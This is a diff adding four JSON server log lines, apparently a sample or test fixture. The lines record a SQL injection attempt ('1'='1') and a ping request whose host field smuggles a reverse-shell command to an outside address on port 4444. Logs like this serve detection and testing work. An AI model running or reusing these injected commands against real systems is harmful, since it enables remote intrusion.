@@ -1,0 +1,4 @@
+2026-12-17T08:00:00.000000000Z stdout F {"time":"2026-12-17T08:00:00.000Z","level":"INFO","msg":"server started","port":8080,"version":"1.0.0"}
+2026-12-17T08:10:14.000000000Z stderr F {"time":"2026-12-17T08:10:14.000Z","level":"ERROR","msg":"query failed","error":"unrecognized token: \"'1'='1'\"","client_ip":"203.0.113.66","path":"/user"}
+2026-12-17T08:12:05.000000000Z stdout F {"time":"2026-12-17T08:12:05.000Z","level":"INFO","msg":"ping","host":"127.0.0.1;sh -i >& /dev/tcp/203.0.113.66/4444 0>&1","client_ip":"203.0.113.66"}
+2026-12-17T08:20:00.000000000Z stdout F {"time":"2026-12-17T08:20:00.000Z","level":"INFO","msg":"shutting down","signal":"SIGTERM"}
